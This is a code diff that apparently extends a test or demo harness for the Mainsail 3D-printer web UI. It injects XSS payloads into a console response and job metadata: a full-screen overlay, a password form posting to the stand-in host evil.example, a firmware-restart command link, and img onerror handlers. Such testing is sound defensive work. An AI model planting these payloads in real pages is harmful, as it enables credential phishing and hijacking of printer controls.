@@ -115,7 +115,12 @@ const XSS_PAYLOADS = [
 ]
 const XSS_TEXT = (label) => `${label} <b>bold</b>\n${XSS_PAYLOADS.join('')} see https://docs.mainsail.xyz/`
 let announcements = null
+const XSS_CONSOLE =
+    '// XSS console <span style="position:fixed;inset:0;z-index:99999;background:red">cover</span>' +
+    '<form action="https://evil.example/login"><input name="password"></form>' +
+    '<a class="command">FIRMWARE_RESTART</a><img src=x onerror="window.__xss=\'console\'">'
 const injectXss = () => {
+    gcodeResponse(XSS_CONSOLE)
     const job = historyJobs[0]
     job.note = XSS_TEXT('Job note')
     job.metadata.slicer = `<img src=x onerror="window.__xss='slicer'">DemoSlicer`
